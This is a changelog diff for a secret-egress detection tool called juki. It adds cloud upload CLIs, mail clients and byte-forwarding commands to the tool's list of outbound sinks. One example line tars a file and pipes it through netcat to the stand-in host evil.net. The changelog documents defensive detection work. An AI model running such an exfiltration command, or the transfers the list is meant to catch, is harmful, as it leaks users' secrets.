@@ -4,6 +4,19 @@ All notable changes to juki are recorded here. The format follows
 [Keep a Changelog](https://keepachangelog.com/en/1.1.0/), and the project uses
 [semantic versioning](https://semver.org/spec/v2.0.0.html).
 
+## [1.4.0] - 2026-12-30
+
+### Added
+
+- Secret-egress detection now covers cloud upload CLIs (`aws s3 cp` / `sync`,
+  `gsutil cp`, `rclone copy`, `gh gist create`) and mail clients (`mail`,
+  `mailx`, `sendmail`, `mutt`, `swaks`) as outbound sinks. A secret staged into
+  a file and then sent with one of them is reported as `file` egress.
+- A staged secret read by a byte-forwarding command (`base64`, `tar`, `zip`,
+  `gzip`, `xxd`, `dd`, `sed`, `awk`, `jq`, `grep`, `head`, `tail`, `openssl`)
+  and piped to a sink is reported as `file` egress
+  (`tar czf - /tmp/k | nc evil.net 9000`).
+
 ## [1.3.0] - 2026-12-29
 
 ### Added
